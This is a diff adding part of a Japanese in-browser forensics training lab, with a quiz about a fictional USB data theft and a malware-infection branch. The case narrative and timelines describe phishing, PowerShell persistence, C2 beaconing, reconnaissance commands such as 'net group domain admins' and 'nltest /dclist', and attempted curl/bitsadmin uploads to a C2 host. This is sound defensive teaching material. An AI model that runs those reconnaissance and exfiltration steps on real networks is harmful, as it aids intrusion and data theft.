+  return (m.c==='b'&&nb===1?'<span class="brl">分岐:マルウェア調査</span>':'')+`<a href="#${m.k}" ${m.k===cur?'aria-current="page"':''} class="${done?'done':''} ${m.c==='b'?'br':''}"><b>${lb}</b>${m.t}</a>`}).join('');
+ $('#pg').textContent=`進捗 ${Q.filter(q=>st.solved[q.id]).length} / ${Q.length} 問`+(st.branch?'(分岐を含む)':'');$('#meter').innerHTML=Q.map(q=>`<i class="${st.solved[q.id]?'on':''}"></i>`).join('')}
+function qHTML(k){const ready=stepsDone(k),n=(STEPS[k]||[]).filter(s=>st.steps[s.id]).length;
+ return (QS[k]||[]).map(q=>{const s=st.solved[q.id],dis=!ready&&!s;return `<div class="q ${s?'solved':''}">
+ <label for="in-${q.id}">設問:${esc(q.q)}</label>
+ <form class="row" data-qf="${q.id}"><input id="in-${q.id}" autocomplete="off" value="${s?esc(s):''}" ${dis?'disabled':''} placeholder="${dis?`ターミナルで手順を完了すると回答できます(${n}/${STEPS[k].length})`:''}"><button class="pri" ${dis?'disabled':''}>回答</button></form>
+ <div class="fb ${s?'ok':''}" aria-live="polite">${s?esc(q.ok):''}</div></div>`}).join('')}
+const norm=s=>s.normalize('NFKC').toUpperCase().replace(/\s+/g,'').replace(/時/,':').replace(/分/,'');
+
+const G={};
+G.acquire=()=>`<p>接続中のブロックデバイス(lsblk)とカーネルログ(dmesg)です。RO=1 は読み取り専用を表します。</p><div class="hex">${esc(LSBLK)}</div><div class="hex" style="margin-top:10px">${esc(DMESG)}</div>`;
+G.mail=()=>{const t=dec.decode(VFS['invoice.eml'].d);return `<p>メールのヘッダー部分です。件名と差出人名は MIME エンコードされています(デコード結果:件名「【至急】11月分 試作部品 請求書の承認依頼」、差出人「経理部 請求書担当」)。</p><div class="hex">${esc(t.slice(0,t.indexOf('\n\n')))}</div>`};
+G.attach=()=>`<p>ZIP から取り出した検体の先頭部分です。<span class="warn">4D 5A</span>(MZ)は Windows 実行ファイルのシグネチャです。</p>${hexViewer('smp',SAMPLE,{marks:[{s:0,e:2,c:''}]})}`;
+G.exec=()=>`<p>Sysmon のプロセス生成から組み立てた親子関係です(時刻は UTC)。</p><div class="hex">${esc(`explorer.exe
+└─ Seikyusho_202611.pdf.exe          01:39:12Z  (Temp1_Seikyusho_202611.zip から)
+   ├─ DNS update-cdn-sync.example  → 203.0.113.45
+   └─ cmd.exe /c powershell -enc …   01:39:20Z
+      └─ powershell.exe -enc …        01:39:21Z
+         ├─ svchost_upd.exe を作成   (AppData\\Roaming\\Microsoft)
+         ├─ Run\\OneDriveSync を登録
+         └─ svchost_upd.exe            01:39:25Z
+            └─ cmd.exe → whoami / ipconfig / net group   01:52Z〜`)}</div>`;
+G.c2=()=>{const m={};for(const l of ZEEK.conn.split('\n')){if(!l||l[0]==='#')continue;const ip=l.split('\t')[4];m[ip]=(m[ip]||0)+1}const L=Object.entries(m).sort((a,b)=>b[1]-a[1]),mx=L[0][1];
+ return `<p>conn.log の宛先 IP ごとの接続回数です。</p><div class="bars">${L.map(([ip,n])=>`<div><span>${esc(ip)}</span><i class="${ip===C2IP?'hot':''}" style="width:${n/mx*100}%"></i><span>${n}</span></div>`).join('')}</div><p class="small" style="margin-top:10px">最多の 10.20.0.10 は社内 DNS サーバー。外部宛てで突出しているのが 203.0.113.45 です。</p>`};
+G.hash=()=>`<div class="grid"><div class="panel"><h3 style="margin-top:0">証拠保全記録</h3><p class="small">取得時 SHA-256</p><div class="hash">${hashes.rec}</div></div>
+ <div class="panel">${['A','B'].map(x=>`<div class="row"><b>コピー${x}</b><button data-hash="${x}" class="sm">SHA-256 を計算</button><span id="m-${x}"></span></div><div class="hash" id="h-${x}" style="margin:8px 0 14px">${hashes[x]||'未計算'}</div>`).join('')}</div></div>`;
+G.files=()=>`<div class="scroll"><table class="stack"><thead><tr><th>#</th><th>ファイル名</th><th>状態</th><th>開始セクタ</th><th>サイズ</th><th>作成 (JST)</th><th>更新 (JST)</th><th>アクセス (JST)</th></tr></thead><tbody>
+${DIR.map(e=>`<tr class="click" data-f="${e.i}" tabindex="0"><td class="mono">${e.i+1}</td><td class="mono ${e.del?'del':''}">${esc(e.name)}</td><td>${e.del?'<span class="tag r">削除</span>':'<span class="tag">使用中</span>'}</td><td class="mono">${e.s}</td><td class="mono">${e.size}</td><td class="mono">${jst(e.c)}</td><td class="mono">${jst(e.m)}</td><td class="mono">${jst(e.a)}</td></tr>`).join('')}
+</tbody></table></div><div id="fdet" class="panel" style="margin-top:16px"><p class="small" style="margin:0">行を選ぶと生のディレクトリエントリと中身を16進表示します。</p></div>`;
+function fileDetail(e){const d=IMG.slice(e.s*SS,e.s*SS+e.size),sg=sniff(d),match=sg?sg.x.includes(e.ext):null;
+ const verdict=sg?(match?`<span class="tag t">一致</span> 拡張子 .${esc(e.ext)} と中身(${esc(sg.t)})は一致`:`<span class="tag r">不一致</span> 拡張子は .${esc(e.ext)} だが中身は <b>${esc(sg.t)}</b>`):(isText(d)?'<span class="tag">テキスト</span> シグネチャなし':'<span class="tag y">不明</span>');
+ return `<h3 style="margin-top:0" class="mono">${esc(e.name)}</h3><p>${verdict}</p>
+ <p class="small">ディレクトリエントリ(0x${hx(e.o)}):<span class="warn">名前</span> / <span class="ok">開始セクタ</span> / <span style="color:#9aa8ff">サイズ</span> / <span style="color:#ff8a75">作成・更新・アクセス</span>${e.del?' — 先頭が <b class="del">E5</b>=削除済み':''}</p>
+ <div class="hex">${hexRows(e.raw,e.o,0,32,[{s:0,e:11,c:''},{s:12,e:14,c:'t'},{s:14,e:18,c:'b'},{s:18,e:30,c:'r'}])}</div>
+ <p class="small" style="margin-top:14px">データ本体(セクタ ${e.s})</p>${hexViewer('f'+e.i,d,{base:e.s*SS,marks:sg?[{s:sg.at,e:sg.at+sg.b.length,c:''}]:[]})}`}
+G.deleted=()=>{const e=DIR.find(x=>x.del);return `<p>削除済みエントリ <b class="mono del">${esc(e.name)}</b> は開始セクタ ${e.s}(0x${hx(e.s*SS)})、${e.size} バイト。下はその位置の生データです。</p>${hexViewer('del',IMG,{off:e.s*SS,marks:[{s:e.s*SS,e:e.s*SS+e.size,c:'t'}]})}`};
+G.carving=()=>`<p>ディスク全体の16進表示です。セクタ10(0x1400)の先頭に <span class="warn">FF D8 FF</span> があり、どのエントリにも属していません。</p>${hexViewer('cv',IMG,{off:10*SS,marks:[{s:10*SS,e:10*SS+3,c:''}]})}`;
+G.timeline=()=>`<div class="row chips" id="chips">${['all',...Object.keys(EVNAME)].map(k=>`<button data-ev="${k}" aria-pressed="${k==='all'}">${k==='all'?'すべて':k+' '+EVNAME[k]}</button>`).join('')}</div>
+<div class="row" style="margin-top:10px"><input id="evq" placeholder="キーワード検索" style="flex:1 1 260px" aria-label="ログ検索"><label class="row" style="gap:6px"><input type="checkbox" id="tzj" style="min-height:auto;width:20px;height:20px"> 日本時間で表示</label></div>
+<div class="scroll" style="margin-top:12px"><table class="stack"><thead><tr><th>時刻</th><th>ID</th><th>ソース</th><th>内容</th></tr></thead><tbody id="evb"></tbody></table></div>`;
+let evf='all';
+function drawEv(){const b=$('#evb');if(!b)return;const q=($('#evq')?.value||'').toLowerCase(),tz=$('#tzj')?.checked?'JST':'UTC';
+ b.innerHTML=EV.filter(r=>(evf==='all'||String(r[1])===evf)&&(!q||(r[3]+r[2]+r[1]).toLowerCase().includes(q))).map(r=>`<tr><td class="mono" style="white-space:nowrap">${tz==='UTC'?fmt(r[0]*1000,'UTC').replace(' ','T')+'Z':fmt(r[0]*1000,'JST')+' JST'}</td><td class="mono">${r[1]}</td><td>${esc(r[2])}</td><td class="mono" style="font-size:13px">${esc(r[3])}</td></tr>`).join('')}
+G.browser=()=>`<div class="scroll"><table class="stack"><thead><tr><th>id</th><th>url</th><th>title</th><th>last_visit_time</th></tr></thead><tbody>
+${HIST.map(h=>`<tr><td class="mono">${h.id}</td><td class="mono" style="font-size:13px;overflow-wrap:anywhere">${esc(h.url)}</td><td>${esc(h.title)}</td><td class="mono">${h.raw}</td></tr>`).join('')}</tbody></table></div>`;
+
+G.memory=()=>`<p>Volatility 3 の windows.pstree と windows.netscan の結果です(時刻は UTC)。</p><div class="hex">${esc(volPlugin('pstree','3',{pids:[]}))}</div><div class="hex" style="margin-top:10px">${esc(volPlugin('netscan','3',{pids:[]}))}</div>`;
+G.memart=()=>`<p>コンソール履歴(cmdscan)とシェルバッグ(shellbags)の結果です。</p><div class="hex">${esc(cmdscanTxt(CON_SATO))}</div><div class="hex" style="margin-top:10px">${esc(shellbagsTxt())}</div>`;
+G.steg=()=>`<p>Desktop/MITRE の5つの画像です。見た目では区別できません。</p><div class="row" style="flex-wrap:wrap;gap:12px">${Object.keys(FMETA).map(n=>`<figure style="margin:0;background:#fff;padding:6px;border-radius:8px"><img src="${URL.createObjectURL(new Blob([VFS[n].d],{type:'image/png'}))}" alt="${esc(n)}" style="display:block;width:160px"><figcaption class="mono" style="color:#0b1433;font-size:12px">${esc(n.slice(MITRE_DIR.length))}<br>${VFS[n].d.length.toLocaleString()} バイト</figcaption></figure>`).join('')}</div>`;
+G.lotl=()=>`<p>svchost_upd.exe(PID 6612)の子の cmd.exe(PID 7904)に残っていたコマンド履歴です。</p><div class="hex">${esc(cmdscanTxt(CON_ATK))}</div>`;
+const FACTS_A=[
+ ['q0a','2026-11-23 10:14','ライトブロッカー経由で /dev/sdb を dd により物理イメージ取得。原本とイメージの SHA-256 一致を確認(EV-001)。'],
+ ['q1','2026-11-23 10:14','証拠 EV-001 の SHA-256 が取得時記録と一致(コピーA)。コピーBは改変あり、解析対象外。'],
+ ['ma2','2026-11-20 22:04','エクスプローラーで \\\\fs01\\projects を開き、別プロジェクト KESTREL の design フォルダも閲覧(シェルバッグ)。コピーの痕跡は未確認。'],
+ ['q5','2026-11-20 22:05','Kingston DataTraveler(S/N 60A44C413E2B)接続。21:58 のログオン失敗後、22:01 に sato がログオン。'],
+ ['ma1','2026-11-20 22:07','cmd.exe で robocopy を実行し、\\\\fs01\\projects\\AURORA フォルダ全体(14 ファイル、約 38 MB)を USB の E:\\AURORA へ複製(メモリ上のコンソール履歴)。'],
+ ['q2','2026-11-20 22:09','\\\\fs01 の aurora_spec.pdf を HOLIDAY.JPG に偽装してローカル保存(22:07 読み出し、22:08 USBへ書き込み)。'],
+ ['q7','2026-11-20 22:13','dropvault.example にアップロードし共有リンクを作成(q6)。'],
+ ['sq2','2026-11-20 22:14','デスクトップの MITRE フォルダで、ロゴ画像に共有リンク(IEND の後ろに追加)とパスワード(tEXt チャンクに Base64)を隠蔽。外部への受け渡し準備とみられる。'],
+ ['sq5','2026-11-20 22:14','同じフォルダの画像に、次の標的「KESTREL/design 12/05」(LSB)と外部の連絡先 broker77@mail.example(本物と同じ画像に付けた ADS)も隠されていた。'],
+ ['q3','2026-11-20 22:15','手順メモ TRANSFER.TXT を削除。メモには USB シリアルと手順が記載。'],
+ ['mq1','2026-11-21 08:39','稼働中の SATO-PC からメモリを取得(EV-002)。sato のセッションは画面ロックのまま残り、外部 203.0.113.45 と通信中の svchost_upd.exe(PID 6612、親 explorer.exe)を確認。'],
+ ['q4','—','未割り当て領域から AURORA 設計図(REV.3)の JPEG を復元。過去にも画像形式で保持していた痕跡。'],
+];
+const CONC_A='2026-11-20 22:01〜22:17(JST)、sato アカウントで業務PCにログオンし、社外秘「AURORA」のフォルダ全体(14 ファイル)を共有フォルダから USB メモリへ robocopy で複製し、さらに拡張子を偽装してローカル保存したうえで外部ファイル転送サービスへアップロードし、手順メモを削除した可能性が高い。別プロジェクト KESTREL のフォルダも閲覧しており、ファイルサーバー側のアクセスログで影響範囲を確認する必要がある。さらに、共有リンクとパスワードをロゴ画像にステガノグラフィで隠して外部の連絡先へ渡す準備をしており、次の標的として KESTREL が記されていたことから、継続的な持ち出しの計画があった疑いがある。ただし端末を操作した人物が本人であるかは、入退室記録や監視カメラなど PC 外の証拠で確認する必要がある。';
+const FACTS_B=[
+ ['bq1','11/19 10:31','請求書を装ったなりすましメールを受信。From は billing@corp.example だが、実際の送信元は c0rp-billing.example(198.51.100.23)で SPF・DMARC とも fail。'],
+ ['bq5','11/19 10:39','添付 ZIP 内の Seikyusho_202611.pdf.exe(二重拡張子)を sato が実行(親プロセス explorer.exe)。'],
+ ['bq6','11/19 10:39','PowerShell(-enc で難読化)で %APPDATA%\\Microsoft\\svchost_upd.exe に複製し、HKCU の Run キー「OneDriveSync」に登録して永続化。'],
+ ['bq8','11/19 10:39〜','update-cdn-sync.example(203.0.113.45)へ 60 秒間隔のビーコン(HTTP POST /gate.php、User-Agent に SyncAgent/2.1)。'],
+ ['ma3','11/19 10:39','Amcache に Seikyusho_202611.pdf.exe と svchost_upd.exe が同じ SHA-1 で記録されており、実行の痕跡を裏付け。'],
+ ['bq5','11/19 10:52','cmd.exe 経由で whoami /all、ipconfig /all、net group "domain admins" /domain を実行(偵察)。'],
+ ['lq1','11/21 01:10','sato の画面ロック中、svchost_upd.exe が起動した隠し cmd.exe(PID 7904)から、whoami、arp -a、nltest /dclist、ping スイープ(10.20.0.0/24)、net view \\\\fs01 で社内を探索(LOTL)。'],
+ ['lq2','11/21 01:17','findstr で \\\\fs01\\finance と hr から「社外秘 / confidential」を含むファイル 37 件を C:\\ProgramData\\Microsoft\\Crypto\\tmp に集め、tar.exe で upd.zip(約 391 MB)に圧縮。'],
+ ['lq3','11/21 01:33','bitsadmin(BITS 非対応で失敗)と curl.exe(HTTP 413、プロキシのサイズ上限で拒否)で C2 へのアップロードを試みたが失敗。upd.zip は端末に残存。'],
+ ['bq8','11/19 11:20','C2 への1回の POST で約 2.4 MB を送信(http.log の request_body_len)。送信内容は未特定のため追加調査が必要。'],
+];
+const CONC_B='2026-11-19 10:31(JST)に受信したなりすましメールの添付ファイルを sato が実行したことで SATO-PC がマルウェアに感染し、Run キーで永続化したうえで、ログオン中は C2 サーバーとのビーコン通信を続けていたと考えられる(11/20 の監査ログにも同じ通信が残っている)。偵察コマンドの実行とまとまったデータ送信が確認されており、認証情報の窃取や横展開の有無を追加で調査する必要がある。さらに 11/21 深夜には、Windows 標準のコマンドだけを使って(LOTL)社内ネットワークを探索し、経理・人事の機密ファイル 37 件を収集・圧縮して C2 へ送ろうとしたが、送信は失敗していた。';
+const IOC_B=()=>[['bq3','SHA-256',SAMPLE_H+'(Seikyusho_202611.pdf.exe / svchost_upd.exe)'],['bq4','ドメイン','update-cdn-sync.example'],['bq7','IP アドレス','203.0.113.45(TCP/80)'],['bq8','URI / User-Agent','POST /gate.php / '+UA],['bq1','送信元','c0rp-billing.example、bounce-7731@c0rp-billing.example'],['bq2','送信元 IP','198.51.100.23'],['ma3','SHA-1',SAMPLE_SHA1+'(Amcache の記録と一致)'],['bq6','ファイル','%APPDATA%\\Microsoft\\svchost_upd.exe'],['bq6','レジストリ','HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\OneDriveSync'],['bq4','ミューテックス','Global\\MtxSync_8F3A2C'],['lq3','ファイル','C:\\ProgramData\\Microsoft\\Crypto\\upd.zip(収集データの圧縮ファイル)'],['lq3','URI','POST /up.php(アップロード先)']];
+const ACT_B=['C:\\ProgramData\\Microsoft\\Crypto の upd.zip と tmp フォルダを保全し、盗まれかけた 37 件のファイルと影響を受ける部署を特定する','\\\\fs01 の finance / hr 共有のアクセスログで、11/21 深夜の sato アカウントによるアクセスと他の端末からのアクセスを確認する','端末 SATO-PC はすでに押収済み。他の証拠と同様に保全したうえで、検体の詳細解析(動的解析は隔離環境で)を行う','IOC(ドメイン、IP、ハッシュ)をプロキシ、DNS、ファイアウォール、EDR でブロック・監視する','同じメール(Message-ID、送信元ドメイン)を受信した利用者を洗い出し、メールを削除する','全端末をハッシュ値、Run キー、通信先でスイープし、他の感染がないか確認する','sato のパスワードをリセットし、偵察後の横展開や不審なログオンがないか調べる','類似ドメイン c0rp-billing.example からのメールを受信拒否する'];
+const REL='情報持ち出しとの関係:USB メモリへの複製は 22:01 の対話型ログオン(端末の前での操作)と物理的な USB 接続を伴い、メモリに残ったコンソール履歴からも sato のセッションで robocopy などのコマンドが対話的に入力されたことが分かるため、マルウェアによる遠隔操作ではなく端末の前にいた人物の行為と考えられる。ただし 11/19 11:20 の約 2.4 MB の送信内容は不明で、AURORA 関連のデータが C2 経由でも流出した可能性は否定できない。マルウェアの存在は「本人の操作ではない」という主張の余地も生むため、入退室記録などの PC 外の証拠とあわせて評価する必要がある。一方、11/21 01:10 以降の探索・収集・圧縮・送信の試行は、sato の画面がロックされている間に svchost_upd.exe の子プロセスとして実行されており、攻撃者による遠隔操作と考えられる。';
+function reportPage(){const Q=visQ(),all=Q.every(q=>st.solved[q.id]),B=st.branch,aAll=MS.filter(m=>m.c==='a').flatMap(m=>QS[m.k]||[]).every(q=>st.solved[q.id]),lab=t=>/^\d{4}-/.test(t)?t.slice(5,10).replace('-','/')+' '+t.slice(11):t;
+ const li=f=>st.solved[f[0]]?`<li><b>${lab(f[1])}</b><span>${esc(f[2])}</span></li>`:`<li><b>?</b><span class="small">未解明(${esc(MS.find(m=>QS[m.k]?.some(q=>q.id===f[0])).t)}の設問を解くと表示)</span></li>`;
+ return `<h2>解析結果の報告</h2>
+ <p class="why">報告書には、事実(何が観察されたか)と推定(そこから何が言えるか)を分け、各事実の根拠となる証拠・使用したコマンド・タイムゾーン(ここでは JST)を明記します。調査中に別の事案が見つかった場合は、その所見と本件との関係も整理します。</p>
+ <h3>情報持ち出し</h3><ol class="steps">${FACTS_A.map(li).join('')}</ol>
+ ${B?`<h3>分岐:マルウェア感染</h3><ol class="steps">${FACTS_B.map(li).join('')}</ol>
+ <h3>IOC 一覧</h3><div class="scroll"><table class="ioc"><tbody>${IOC_B().map(([q,k,v])=>`<tr><td>${esc(k)}</td><td class="mono" style="overflow-wrap:anywhere">${st.solved[q]?esc(v):'<span class="small">未解明</span>'}</td></tr>`).join('')}</tbody></table></div>`:aAll?`<div class="panel" style="margin-top:16px;border-color:var(--red)"><b>まだ見つかっていない手がかりがあります。</b><p class="small" style="margin:6px 0 0">この端末には、持ち出しとは別の不審な痕跡が残っています。タイムラインの見慣れないイベント ID や、ファイル一覧にある見慣れない実行ファイルを調べてみましょう。</p></div>`:''}
+ ${all?`<div class="panel" style="margin-top:18px"><h3 style="margin-top:0">結論(推定)</h3><p>${CONC_A}</p>${B?`<p>${CONC_B}</p><p>${REL}</p><h3>推奨対応</h3><ol>${ACT_B.map(x=>`<li>${esc(x)}</li>`).join('')}</ol>`:''}<button class="pri" id="cprep">報告書テキストをコピー</button> <span id="cpmsg" class="small"></span></div>`:`<p class="small" style="margin-top:14px">見つかっている設問 ${Q.length} 問をすべて解くと、結論と報告書テキストが表示されます(現在 ${Q.filter(q=>st.solved[q.id]).length} 問)。</p>`}
+ <p style="margin-top:20px"><button id="reset">進捗をリセット</button></p>`}
+function page(k){const m=MS.find(x=>x.k===k),i=MS.filter(x=>x.c===m.c).indexOf(m);
+ if(k==='report')return reportPage();
+ if(m.c==='b'&&!st.branch)return `<h2>まだ見つかっていない分岐です</h2><p>情報持ち出しの調査を進める中で、ある手がかりを見つけると、この調査が始まります。</p><p><a href="#acquire">最初の演習に戻る</a></p>`;
+ if(k==='tools')return `<h2>フリー端末</h2><p class="why">この事件の証拠ファイル(分岐で追加されたものを含む)を自由に調べたり、手元のファイルを読み込んでコマンドを試したりできます。ファイルはブラウザ内だけで扱われ、どこにも送信されません。</p>
+ <div class="tg">${termHTML('tools')}<aside class="panel"><h3 style="margin-top:0">ファイルを持ち込む</h3><label class="drop" id="drop" for="fin">ドロップ、または押して選択<input type="file" id="fin" multiple style="display:none"></label><p class="small" id="upmsg">読み込んだファイルは /case に置かれ、<code>file</code>、<code>sha256sum</code>、<code>xxd</code>、<code>strings</code> などで調べられます。</p></aside></div>
+ <h3>コマンド早見表</h3><div class="cheat">${[['ls -l','ファイル一覧とサイズ'],['file X','中身から形式を判定'],['xxd -l 64 X','先頭64バイトを16進表示'],['xxd -s 0x1400 -l 32 X','オフセット指定で表示'],['strings -n 8 X','8文字以上の文字列を抽出'],['sha256sum X','ハッシュ値を計算'],['fls -d IMG','削除済みエントリ一覧'],['icat IMG N > out','エントリNを取り出して保存'],['sigfind -b 512 FFD8FF IMG','JPEG ヘッダのセクタ検索'],['vol -f memory.raw windows.pstree','プロセスの親子関係'],['zsteg X.png','LSB などの埋め込みを検出'],['getfattr -n ntfs.streams.list X','NTFS の ADS を一覧'],['vol -f memory.raw windows.netscan','ネットワーク接続'],['dd if=IMG of=out bs=512 skip=S count=C','セクタ範囲の切り出し'],['foremost -t jpg -i IMG -o out','自動カービング'],['grep -i usb events.csv','大文字小文字を無視して検索'],['cut -d, -f1,2 events.csv','CSV の列を抜き出す'],['TZ=Asia/Tokyo date -d @1795179912','Unix秒を日本時間に'],['lsblk','ディスクと RO フラグを一覧'],['dc3dd if=/dev/sdb hof=x.img hash=sha256','ハッシュ付きでイメージ取得'],['sqlite3 -header DB "SELECT …"','SQL で履歴を検索'],['sha256sum -c manifest.sha256','ハッシュ一覧で一括検証'],['emldump.py -s 3 -d mail.eml > a.zip','添付ファイルの取り出し'],['unzip -l a.zip','ZIP の中身を一覧'],['base64 -d | iconv -f UTF-16LE -t UTF-8','PowerShell -enc の復号'],['grep -v "^#" conn.log | cut -f5 | sort | uniq -c | sort -rn','宛先ごとの接続回数']].map(([c,d])=>`<div><code>${esc(c)}</code><br><span class="small">${d}</span></div>`).join('')}</div>`;
+ return `<h2>${m.c==='b'?'B':''}${i+1}. ${m.T}</h2><p class="why">${m.why}</p>
+ <div class="tg">${termHTML(k)}<aside class="panel" id="steps-${k}">${stepsHTML(k)}</aside></div>
+ <div id="qs-${k}">${qHTML(k)}</div>
+ <details><summary>解説</summary><p>${m.ex}</p></details>
+ <details class="gui"><summary>GUI で同じデータを見る(補助ビュー)</summary><div style="margin-top:12px">${G[k]()}</div></details>`}
+
+function show(){let k=location.hash.slice(1);if(!MS.some(m=>m.k===k))k='acquire';
+ renderNav(k);for(const id in HV)delete HV[id];$('#view').innerHTML=page(k);
+ const to=$('#tout-'+k);if(to){to.innerHTML=tget(k).html;to.scrollTop=to.scrollHeight}
+ Object.keys(HV).forEach(drawHV);if(k==='timeline')drawEv();cmp()}
+function cmp(){for(const x of['A','B']){const m=$('#m-'+x);if(m&&hashes[x])m.innerHTML=hashes[x]===hashes.rec?'<span class="tag t">記録と一致</span>':'<span class="tag r">記録と不一致</span>'}}
+async function addUploads(files){const names=[];for(const f of files){let n=f.name.replace(/[\s/\\]+/g,'_');if(VFS[n]?.orig)n='upload_'+n;put(n,new Uint8Array(await f.arrayBuffer()));names.push(n)}
+ $('#upmsg').textContent=`/case に追加しました: ${names.join(', ')}`;tline('tools','k',`[アップロード] ${names.join(', ')} を /case に追加しました。例: file ${names[0]}`)}
+
+/* ========= イベント ========= */
+document.addEventListener('submit',async e=>{
+ const k=e.target.dataset.tf;if(k){e.preventDefault();const inp=$('#tin-'+k),v=inp.value;inp.value='';inp.disabled=true;try{await runLine(k,v)}finally{inp.disabled=false;inp.focus()}return}
+ const id=e.target.dataset.qf;if(!id)return;e.preventDefault();
+ const q=ALLQ.find(x=>x.id===id),v=$('#in-'+id).value,box=e.target.closest('.q'),fb=box.querySelector('.fb');
+ if(q.a.some(a=>norm(a)===norm(v))){st.solved[id]=v.trim();save();box.classList.add('solved');fb.className='fb ok';fb.textContent=q.ok;renderNav(location.hash.slice(1)||'acquire')}
+ else{fb.className='fb warn';fb.textContent=v.trim()?'違うようです。ターミナルの出力をもう一度確認しましょう。':'回答を入力してください。'}});
+document.addEventListener('keydown',e=>{const t=e.target;
+ if(t.matches?.('.tin input')){const k=t.closest('form').dataset.tf,T=tget(k);
+  if(e.key==='Tab'){e.preventDefault();complete(k,t)}
+  else if(e.key==='ArrowUp'){e.preventDefault();if(T.hi>0){T.hi--;t.value=T.hist[T.hi]}}
+  else if(e.key==='ArrowDown'){e.preventDefault();if(T.hi<T.hist.length){T.hi++;t.value=T.hist[T.hi]??''}}
+  else if(e.key==='l'&&e.ctrlKey){e.preventDefault();T.html='';$('#tout-'+k).innerHTML=''}}
+ if(e.key==='Enter'&&t.matches?.('tr[data-f]'))t.click()});
+document.addEventListener('click',async e=>{
+ const tm=e.target.closest('.tout');if(tm&&!getSelection().toString())$('#tin-'+tm.id.slice(5))?.focus();
+ const t=e.target.closest('button,tr[data-f]');if(!t)return;
+ if(t.dataset.ex){const inp=$('#tin-'+t.dataset.k);inp.value=t.dataset.ex;inp.focus();inp.scrollIntoView({block:'nearest'})}
+ else if(t.dataset.hash){const x=t.dataset.hash;t.disabled=true;hashes[x]=await digest('SHA-256',x==='A'?IMG:COPY_B);$('#h-'+x).textContent=hashes[x];t.disabled=false;cmp()}
+ else if(t.dataset.f!==undefined&&t.tagName==='TR'){document.querySelectorAll('tr.sel').forEach(r=>r.classList.remove('sel'));t.classList.add('sel');const en=DIR[+t.dataset.f];$('#fdet').innerHTML=fileDetail(en);drawHV('f'+en.i)}
+ else if(t.dataset.hp){const id=t.closest('[data-hv]').dataset.hv,v=HV[id];v.off=Math.max(0,Math.min(v.off+(+t.dataset.hp)*v.page,Math.floor((v.u.length-1)/v.page)*v.page));drawHV(id)}
+ else if(t.dataset.hj!==undefined){const id=t.closest('[data-hv]').dataset.hv,v=HV[id],n=parseInt($('#hvj-'+id).value.replace(/^0x/i,''),16);if(!isNaN(n)){v.off=Math.max(0,Math.min(Math.floor((n-v.base)/16)*16,v.u.length-1));drawHV(id)}}
+ else if(t.dataset.ev){evf=t.dataset.ev;document.querySelectorAll('#chips button').forEach(b=>b.setAttribute('aria-pressed',b===t));drawEv()}
+ else if(t.id==='cprep'){const B=st.branch,txt=['事件番号 2026-1120 解析報告(時刻はJST)','','[情報持ち出し]',...FACTS_A.map(f=>`${f[1]}  ${f[2]}`),...(B?['','[分岐:マルウェア感染]',...FACTS_B.map(f=>`${f[1]}  ${f[2]}`),'','IOC',...IOC_B().map(([,k,v])=>`  ${k}: ${v}`)]:[]),'','結論(推定): '+CONC_A,...(B?[CONC_B,REL,'','推奨対応',...ACT_B.map((x,i)=>`  ${i+1}. ${x}`)]:[])].join('\n');
+  try{await navigator.clipboard.writeText(txt);$('#cpmsg').textContent='コピーしました'}catch(err){$('#cpmsg').textContent='コピーできませんでした'}}
+ else if(t.id==='reset'){st={solved:{},steps:{},branch:0};save();location.reload()}});
+document.addEventListener('input',e=>{if(e.target.id==='evq')drawEv()});
+document.addEventListener('change',e=>{if(e.target.id==='tzj')drawEv();if(e.target.id==='fin'&&e.target.files.length)addUploads([...e.target.files])});
+document.addEventListener('dragover',e=>{const d=e.target.closest?.('#drop');if(d){e.preventDefault();d.classList.add('over')}});
+document.addEventListener('dragleave',e=>{const d=e.target.closest?.('#drop');if(d)d.classList.remove('over')});
+document.addEventListener('drop',e=>{const d=e.target.closest?.('#drop');if(d){e.preventDefault();d.classList.remove('over');if(e.dataTransfer.files.length)addUploads([...e.dataTransfer.files])}});
+window.addEventListener('hashchange',()=>{show();scrollTo(0,0)});
+
+async function start(data){try{const s=JSON.parse(localStorage.getItem(LS)||'null');if(s?.solved)st={solved:s.solved,steps:s.steps||{},branch:s.branch||0}}catch(e){}
+ if(data?.solved)st={solved:{...st.solved,...data.solved},steps:{...st.steps,...(data.steps||{})},branch:st.branch||data.branch||0};
+ await initVFS();show()}
+window.claude?.hot?.snapshot?.(()=>st);
+window.claude?.hot?.ready?window.claude.hot.ready(start):start(window.claude?.hot?.data??{});
+}
+</script>
+</body>
+</html>
